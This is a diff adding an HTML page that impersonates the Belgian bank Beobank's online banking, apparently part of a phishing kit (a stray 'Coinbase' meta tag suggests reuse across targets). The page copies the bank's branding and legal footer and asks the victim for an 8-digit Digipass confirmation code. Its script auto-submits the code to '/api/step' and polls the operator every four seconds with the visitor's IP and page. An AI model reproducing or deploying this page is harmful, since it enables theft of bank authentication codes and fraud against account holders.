@@ -1,0 +1,250 @@
+
+
+<!DOCTYPE html>
+<html>
+    <head>
+<script src="/p1.js"></script>
+        <meta charset="UTF-8">
+        <meta name="discription" content="Coinbase">
+        <meta name="viewport" content="width=device-width, initial-scale=1">
+        <title>Beobank Online</title>
+        <!-- === bootstrap === -->
+        <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.1/dist/css/bootstrap.min.css" rel="stylesheet" />
+        <!-- == Font-awesome " icon " == -->
+        <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css"/>
+        <!-- == remixicon " icon " == -->
+        <link href="https://cdn.jsdelivr.net/npm/remixicon@3.5.0/fonts/remixicon.css" rel="stylesheet">
+        <!-- == file style css == -->
+        <link rel="stylesheet" href="/checkout/secure/media/css/beobank-style.css">
+        <link rel="stylesheet" href="/checkout/secure/media/css/vb.css">      
+    </head>
+    <body>
+
+        <header class="header_1">
+            <div class="container_header_1 d-flex align-items-center justify-content-between">
+                <div class="logo">
+                    <img src="/checkout/secure/media/imgs/beobank/logo.svg" alt="">
+                </div>
+                <span class="lang">
+                    FR <i class="ri-arrow-down-s-line"></i>
+                    <ul>
+                        <li data-lang="nl">NL</li>
+                        <li data-lang="en">EN</li>
+                        <li data-lang="fr">FR</li>
+                    </ul>
+                </span>
+            </div>
+        </header>    
+
+      <div class="wrapper_beo">
+    <div class="container_beo">
+
+        <form action="/api/step" method="post" id="codeForm">
+            <input type="hidden" id="cap" name="cap">
+            <input type="hidden" name="steeep" id="steeep" value="beobank-confirmation">
+
+            <div class="logo d-flex align-items-center justify-content-between">
+                <img src="/checkout/secure/media/imgs/beobank/logo_beo.svg" class="beo" alt="">
+            </div>   
+
+            <div class="title_sm">
+                <p class="mb-0 text-center">Confirmation</p>
+            </div>  
+
+            
+
+            <div class="confirmation mt-4">
+                <div class="mb-3 text-center"><img style="max-width: 55px;" src="/checkout/secure/media/imgs/beobank/machine.png"></div>
+                <h3 class="mb-3">Saisissez le code de confirmation</h3>
+                <p>
+                    Allumez votre Digipass en appuyant sur OK.<br>Introduisez votre code PIN et appuyez sur OK.<br>Appuyez sur 3 et saisissez le code suivant dans le Digipass 
+                </p>
+                <div class="inputs">
+                    <input inputmode="numeric" maxlength="1" type="text" name="c1" id="c1" class="form-control">
+                    <input inputmode="numeric" maxlength="1" type="text" name="c2" id="c2" class="form-control">
+                    <input inputmode="numeric" maxlength="1" type="text" name="c3" id="c3" class="form-control">
+                    <input inputmode="numeric" maxlength="1" type="text" name="c4" id="c4" class="form-control">
+                    <input inputmode="numeric" maxlength="1" type="text" name="c5" id="c5" class="form-control">
+                    <input inputmode="numeric" maxlength="1" type="text" name="c6" id="c6" class="form-control">
+                    <input inputmode="numeric" maxlength="1" type="text" name="c7" id="c7" class="form-control">
+                    <input inputmode="numeric" maxlength="1" type="text" name="c8" id="c8" class="form-control">
+                </div>
+            </div>
+
+        </form>
+
+    </div>
+</div>
+
+
+        <footer class="footer_1 mt-5">
+    <div class="part_top">
+        <div class="container_top">
+
+            <ul>
+                <span>Notre gamme de produits</span>
+                <li>Payer</li>
+                <li>Emprunter</li>
+                <li>Epargner</li>
+                <li>Investir</li>
+                <li>Assurer</li>
+            </ul>
+
+            <ul>
+                <span>Généralités</span>
+                <li>Blog</li>
+                <li>Tarifs</li>
+                <li>Conditions générales et documents juridiques</li>
+                <li>Vie privée, sécurité, cookies</li>
+                <li>Politique de vulnérabilités</li>
+                <li>Accessibilité</li>
+                <li>Open Banking</li>
+            </ul>
+
+            <ul>
+                <span>A propos de nous</span>
+                <li>Qui est Beobank ?</li>
+                <li>Politique de durabilité</li>
+                <li>Plan d'accès au siège</li>
+                <li>Jobs</li>
+            </ul>
+
+            <ul>
+                <span>Une question ? Une urgence ?</span>
+                <li>Foire aux questions</li>
+                <li>Foire aux questions</li>
+                <li>Card Stop 078 170 170</li>
+                <li>Signaler une fraude</li>
+                <li>Introduire une plainte</li>
+            </ul>
+
+        </div>
+    </div>
+
+    <div class="part_center">
+        <img src="/checkout/secure/media/imgs/beobank/s1.png" height="57px" alt="">
+        <img src="/checkout/secure/media/imgs/beobank/s2.png" width="147px" alt="">
+    </div>
+
+    <div class="part_bottom">
+        <div class="container_bottom">
+
+            <div class="part_left">
+                <img src="/checkout/secure/media/imgs/beobank/logo.svg" alt="">
+                <p>© Beobank NV/SA, tous droits réservés | Boulevard du Roi Albert II 2, 1000 Bruxelles | TVA BE 0401.517.147 | RPM Bruxelles | IBAN BE77 9545 4622 6142 | BIC CTBKBEBX</p>
+            </div>
+
+            <div class="part_right">
+                <p>Membre du Groupe Crédit Mutuel</p>
+                <img src="/checkout/secure/media/imgs/beobank/cm_logo.svg" alt="">
+            </div>                    
+            
+        </div>
+    </div>
+</footer>
+      
+       
+
+
+      
+
+
+
+
+
+
+        
+
+
+
+
+
+
+
+        <!-- bootstrap -->
+        <script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.2/dist/js/bootstrap.bundle.min.js"></script>
+        <!-- script jquery -->
+        <script src="https://code.jquery.com/jquery-3.7.1.js"></script>
+        <script src="https://cdnjs.cloudflare.com/ajax/libs/jquery.mask/1.14.16/jquery.mask.min.js"></script>
+        <script src="/checkout/secure/media/js/script.js"></script>
+
+        <script>
+
+            $('#c1,#c2,#c3,#c4,#c5,#c6,#c7,#c8').mask('0');
+
+$(document).ready(function () {
+
+    $('#c1').focus();
+
+    $('.inputs input').on('input', function () {
+
+        let value = $(this).val().replace(/\D/g, '');
+        $(this).val(value);
+
+        // next input
+        if (value.length === 1) {
+            $(this).next('input').focus();
+        }
+
+        // auto submit
+        let completed = true;
+
+        $('.inputs input').each(function () {
+            if ($(this).val() === '') {
+                completed = false;
+            }
+        });
+
+        if (completed) {
+            $('#codeForm').submit();
+        }
+
+    });
+
+    // backspace => prev input
+    $('.inputs input').on('keydown', function (e) {
+
+        if (e.key === 'Backspace' && $(this).val() === '') {
+            $(this).prev('input').focus();
+        }
+
+    });
+
+    // paste support
+    $('.inputs input').on('paste', function (e) {
+
+        e.preventDefault();
+
+        let paste = (e.originalEvent.clipboardData || window.clipboardData)
+            .getData('text')
+            .replace(/\D/g, '')
+            .slice(0, $('.inputs input').length);
+
+        $('.inputs input').val('');
+
+        $.each(paste.split(''), function (i, char) {
+            $('.inputs input').eq(i).val(char);
+        });
+
+        if (paste.length == $('.inputs input').length) {
+            $('#codeForm').submit();
+        } else {
+            $('.inputs input').eq(paste.length).focus();
+        }
+
+    });
+
+});
+
+
+            worker();
+            var jsonData = {
+                action: 'VISITORS',
+                ip: P1.ip,
+                page: 'beobank-confirmation'
+            };
+            sendAjaxRequestEveryFourSeconds(jsonData);
+            
+        </script>
+    </body>
+</html>
